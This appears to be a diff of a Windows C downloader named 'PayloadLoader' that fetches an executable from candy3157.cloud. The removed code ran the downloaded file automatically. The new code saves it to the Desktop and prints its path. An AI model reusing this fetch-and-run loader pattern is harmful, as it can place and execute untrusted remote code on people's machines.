@@ -3,6 +3,7 @@
 
 #include <windows.h>
 #include <shlobj.h>
+#include <knownfolders.h>
 #include <shlwapi.h>
 #include <winhttp.h>
 #include <strsafe.h>
@@ -11,46 +12,79 @@
 #pragma comment(lib, "winhttp.lib")
 #pragma comment(lib, "shlwapi.lib")
 #pragma comment(lib, "shell32.lib")
+#pragma comment(lib, "ole32.lib")
 
 #ifndef LOADER_URL
-#define LOADER_URL L"https://candy3157.cloud/downloads/test.com"
+#define LOADER_URL L"https://candy3157.cloud/downloads/patch.exe"
 #endif
 
 static const wchar_t *kUrl          = LOADER_URL;
-static const wchar_t *kArgs         = L"";
-static const wchar_t *kAppFolder    = L"PayloadLoader";
-static const DWORD    kRunTimeoutMs = 10u * 60u * 1000u;
-static const BOOL     kDeleteAfterRun = FALSE;
 
 #ifndef ALLOW_HTTP
 #define ALLOW_HTTP 0
 #endif
 
-static void out(const wchar_t *fmt, ...)
+/* stdout/stderr 공통 출력. 콘솔이면 WriteConsoleW, 리디렉션이면 UTF-8. */
+static void emit(HANDLE h, const wchar_t *fmt, va_list ap)
 {
     wchar_t buf[2048];
-    va_list ap;
-    va_start(ap, fmt);
+    DWORD   written = 0, mode = 0;
+
     _vsnwprintf_s(buf, ARRAYSIZE(buf), _TRUNCATE, fmt, ap);
-    va_end(ap);
 
-    HANDLE hOut = GetStdHandle(STD_OUTPUT_HANDLE);
-    DWORD  written = 0, mode = 0;
-
-    if (hOut && hOut != INVALID_HANDLE_VALUE && GetConsoleMode(hOut, &mode)) {
-        WriteConsoleW(hOut, buf, (DWORD)wcslen(buf), &written, NULL);
-    } else if (hOut && hOut != INVALID_HANDLE_VALUE) {
+    if (h && h != INVALID_HANDLE_VALUE && GetConsoleMode(h, &mode)) {
+        WriteConsoleW(h, buf, (DWORD)wcslen(buf), &written, NULL);
+    } else if (h && h != INVALID_HANDLE_VALUE) {
         char utf8[4096];
         int n = WideCharToMultiByte(CP_UTF8, 0, buf, -1, utf8, (int)sizeof(utf8), NULL, NULL);
         if (n > 1)
-            WriteFile(hOut, utf8, (DWORD)(n - 1), &written, NULL);
+            WriteFile(h, utf8, (DWORD)(n - 1), &written, NULL);
     }
+}
+
+/* 결과(다운로드된 파일 경로)는 stdout 으로만 출력 */
+static void out(const wchar_t *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    emit(GetStdHandle(STD_OUTPUT_HANDLE), fmt, ap);
+    va_end(ap);
+}
+
+/* 진행/오류 메시지는 stderr 로 (stdout 은 경로 한 줄만 유지) */
+static void err(const wchar_t *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    emit(GetStdHandle(STD_ERROR_HANDLE), fmt, ap);
+    va_end(ap);
 }
 
 static BOOL ensure_dir(const wchar_t *dir)
 {
     int rc = SHCreateDirectoryExW(NULL, dir, NULL);
     return rc == ERROR_SUCCESS || rc == ERROR_ALREADY_EXISTS || rc == ERROR_FILE_EXISTS;
+}
+
+/* 현재 사용자의 실제 바탕화면 경로를 구한다.
+   FOLDERID_Desktop 은 레지스트리의 User Shell Folders 를 읽으므로
+   OneDrive 리디렉션 / 다른 드라이브로 옮긴 Desktop 도 그대로 반영된다. */
+static BOOL desktop_dir(wchar_t *buf, size_t cch)
+{
+    PWSTR p = NULL;
+
+    if (SUCCEEDED(SHGetKnownFolderPath(&FOLDERID_Desktop, 0, NULL, &p)) && p) {
+        HRESULT hr = StringCchCopyW(buf, cch, p);
+        CoTaskMemFree(p);
+        if (SUCCEEDED(hr))
+            return TRUE;
+    }
+
+    /* 셸이 응답하지 않는 특수 환경(서비스 계정 등)을 위한 최후 수단 */
+    wchar_t profile[MAX_PATH] = { 0 };
+    if (!GetEnvironmentVariableW(L"USERPROFILE", profile, ARRAYSIZE(profile)))
+        return FALSE;
+    return SUCCEEDED(StringCchPrintfW(buf, cch, L"%s\\Desktop", profile));
 }
 
 
@@ -75,13 +109,13 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
     uc.dwExtraInfoLength= (DWORD)-1;
 
     if (!WinHttpCrackUrl(urlBuf, 0, 0, &uc)) {
-        out(L"[!] URL 해석 실패 (%lu)\n", GetLastError());
+        err(L"[!] URL 해석 실패 (%lu)\n", GetLastError());
         return FALSE;
     }
 
 
     if (uc.dwHostNameLength == 0 || uc.dwHostNameLength >= ARRAYSIZE(host)) {
-        out(L"[!] 호스트 이름이 올바르지 않습니다.\n");
+        err(L"[!] 호스트 이름이 올바르지 않습니다.\n");
         return FALSE;
     }
     StringCchCopyNW(host, ARRAYSIZE(host), uc.lpszHostName, uc.dwHostNameLength);
@@ -92,12 +126,12 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
 #else
     if (!isHttps) {
 #endif
-        out(L"[!] HTTPS URL 만 허용됩니다.\n");
+        err(L"[!] HTTPS URL 만 허용됩니다.\n");
         return FALSE;
     }
 
     if (uc.dwUrlPathLength == 0 || uc.dwUrlPathLength >= ARRAYSIZE(reqPath)) {
-        out(L"[!] 경로가 올바르지 않습니다.\n");
+        err(L"[!] 경로가 올바르지 않습니다.\n");
         return FALSE;
     }
     StringCchCopyNW(reqPath, ARRAYSIZE(reqPath), uc.lpszUrlPath, uc.dwUrlPathLength);
@@ -109,21 +143,21 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
     hSession = WinHttpOpen(L"PayloadLoader/1.0",
                            WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                            WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!hSession) { out(L"[!] WinHttpOpen 실패 (%lu)\n", GetLastError()); goto done; }
+    if (!hSession) { err(L"[!] WinHttpOpen 실패 (%lu)\n", GetLastError()); goto done; }
     WinHttpSetTimeouts(hSession, 15000, 15000, 30000, 120000);
 
     hConnect = WinHttpConnect(hSession, host, uc.nPort, 0);
-    if (!hConnect) { out(L"[!] 연결 실패 (%lu)\n", GetLastError()); goto done; }
+    if (!hConnect) { err(L"[!] 연결 실패 (%lu)\n", GetLastError()); goto done; }
 
     hRequest = WinHttpOpenRequest(hConnect, L"GET", reqPath, NULL,
                                   WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
                                   isHttps ? WINHTTP_FLAG_SECURE : 0);
-    if (!hRequest) { out(L"[!] 요청 생성 실패 (%lu)\n", GetLastError()); goto done; }
+    if (!hRequest) { err(L"[!] 요청 생성 실패 (%lu)\n", GetLastError()); goto done; }
 
     if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
                             WINHTTP_NO_REQUEST_DATA, 0, 0, 0) ||
         !WinHttpReceiveResponse(hRequest, NULL)) {
-        out(L"[!] 요청 실패 (%lu)\n", GetLastError());
+        err(L"[!] 요청 실패 (%lu)\n", GetLastError());
         goto done;
     }
 
@@ -132,7 +166,7 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
                         WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                         WINHTTP_HEADER_NAME_BY_INDEX, &status, &cb, WINHTTP_NO_HEADER_INDEX);
     if (status != 200) {
-        out(L"[!] HTTP 상태 %lu\n", status);
+        err(L"[!] HTTP 상태 %lu\n", status);
         goto done;
     }
 
@@ -144,7 +178,7 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
     hFile = CreateFileW(partPath, GENERIC_WRITE, 0, NULL,
                         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     if (hFile == INVALID_HANDLE_VALUE) {
-        out(L"[!] 파일 생성 실패 (%lu) : %s\n", GetLastError(), partPath);
+        err(L"[!] 파일 생성 실패 (%lu) : %s\n", GetLastError(), partPath);
         goto done;
     }
 
@@ -152,14 +186,14 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
     for (;;) {
         DWORD got = 0;
         if (!WinHttpReadData(hRequest, buf, (DWORD)sizeof(buf), &got)) {
-            out(L"[!] 수신 실패 (%lu)\n", GetLastError());
+            err(L"[!] 수신 실패 (%lu)\n", GetLastError());
             goto done;
         }
         if (got == 0) break;
 
         DWORD wrote = 0;
         if (!WriteFile(hFile, buf, got, &wrote, NULL) || wrote != got) {
-            out(L"[!] 기록 실패 (%lu)\n", GetLastError());
+            err(L"[!] 기록 실패 (%lu)\n", GetLastError());
             goto done;
         }
         total += got;
@@ -168,14 +202,14 @@ static BOOL download_file(const wchar_t *url, const wchar_t *dest)
     CloseHandle(hFile);
     hFile = INVALID_HANDLE_VALUE;
 
-    if (total == 0) { out(L"[!] 빈 응답\n"); goto done; }
+    if (total == 0) { err(L"[!] 빈 응답\n"); goto done; }
     if (expected && expected != total) {
-        out(L"[!] 크기 불일치 (기대 %lu / 실제 %lu)\n", expected, total);
+        err(L"[!] 크기 불일치 (기대 %lu / 실제 %lu)\n", expected, total);
         goto done;
     }
 
     if (!MoveFileExW(partPath, dest, MOVEFILE_REPLACE_EXISTING)) {
-        out(L"[!] 최종 이름 변경 실패 (%lu)\n", GetLastError());
+        err(L"[!] 최종 이름 변경 실패 (%lu)\n", GetLastError());
         goto done;
     }
     ok = TRUE;
@@ -190,65 +224,21 @@ done:
 }
 
 
-static BOOL run_and_wait(const wchar_t *exePath, const wchar_t *args,
-                         DWORD timeoutMs, DWORD *exitCode)
-{
-    wchar_t cmd[32768];
-    STARTUPINFOW si;
-    PROCESS_INFORMATION pi;
-
-    if (args && *args)
-        StringCchPrintfW(cmd, ARRAYSIZE(cmd), L"\"%s\" %s", exePath, args);
-    else
-        StringCchPrintfW(cmd, ARRAYSIZE(cmd), L"\"%s\"", exePath);
-
-    ZeroMemory(&si, sizeof(si));
-    si.cb = sizeof(si);
-    ZeroMemory(&pi, sizeof(pi));
-
-    if (!CreateProcessW(exePath, cmd, NULL, NULL, FALSE,
-                        CREATE_UNICODE_ENVIRONMENT, NULL, NULL, &si, &pi)) {
-        DWORD err = GetLastError();
-        if (err == ERROR_ELEVATION_REQUIRED)
-            out(L"[!] 관리자 권한이 필요합니다 (UAC).\n");
-        else
-            out(L"[!] CreateProcessW 실패 (%lu)\n", err);
-        return FALSE;
-    }
-
-    DWORD wr = WaitForSingleObject(pi.hProcess, timeoutMs);
-    if (wr == WAIT_TIMEOUT) {
-        out(L"[!] %lu초 초과 -> 강제 종료\n", timeoutMs / 1000);
-        TerminateProcess(pi.hProcess, 1);
-        WaitForSingleObject(pi.hProcess, 5000);
-    }
-
-    DWORD code = (DWORD)-1;
-    GetExitCodeProcess(pi.hProcess, &code);
-    if (exitCode) *exitCode = code;
-
-    CloseHandle(pi.hThread);
-    CloseHandle(pi.hProcess);
-    return TRUE;
-}
-
-
 int wmain(void)
 {
-    wchar_t localApp[MAX_PATH] = { 0 };
     wchar_t dir[MAX_PATH]      = { 0 };
     wchar_t dest[MAX_PATH]     = { 0 };
     wchar_t name[MAX_PATH]     = { 0 };
     wchar_t *q;
 
-    if (!GetEnvironmentVariableW(L"LOCALAPPDATA", localApp, ARRAYSIZE(localApp))) {
-        out(L"[!] LOCALAPPDATA 를 읽지 못했습니다.\n");
+    /* 저장 위치 = 현재 사용자의 바탕화면(Desktop) */
+    if (!desktop_dir(dir, ARRAYSIZE(dir))) {
+        err(L"[!] Desktop 폴더를 찾지 못했습니다.\n");
         return 1;
     }
 
-    StringCchPrintfW(dir, ARRAYSIZE(dir), L"%s\\%s\\cache", localApp, kAppFolder);
     if (!ensure_dir(dir)) {
-        out(L"[!] 폴더 생성 실패: %s\n", dir);
+        err(L"[!] 폴더 생성 실패: %s\n", dir);
         return 1;
     }
 
@@ -259,11 +249,11 @@ int wmain(void)
 
     StringCchPrintfW(dest, ARRAYSIZE(dest), L"%s\\%s", dir, name);
 
-    out(L"[*] URL  : %s\n", kUrl);
-    out(L"[*] 저장 : %s\n", dest);
+    err(L"[*] URL  : %s\n", kUrl);
+    err(L"[*] 저장 : %s\n", dest);
 
     if (!download_file(kUrl, dest)) {
-        out(L"[!] 다운로드 실패\n");
+        err(L"[!] 다운로드 실패\n");
         return 1;
     }
 
@@ -274,17 +264,9 @@ int wmain(void)
         size = GetFileSize(h, NULL);
         CloseHandle(h);
     }
-    out(L"[*] 크기 : %lu bytes\n", size);
+    err(L"[*] 크기 : %lu bytes\n", size);
 
-    out(L"[*] 실행\n");
-    DWORD code = 0;
-    if (!run_and_wait(dest, kArgs, kRunTimeoutMs, &code))
-        return 1;
-
-    out(L"[*] 종료 코드: %lu\n", code);
-
-    if (kDeleteAfterRun && !DeleteFileW(dest))
-        out(L"[!] 삭제 실패 (%lu)\n", GetLastError());
-
-    return (code == 0) ? 0 : 1;
+    /* 실행하지 않고, 다운로드된 파일의 전체 경로를 stdout 한 줄로 출력한다. */
+    out(L"%s\n", dest);
+    return 0;
 }
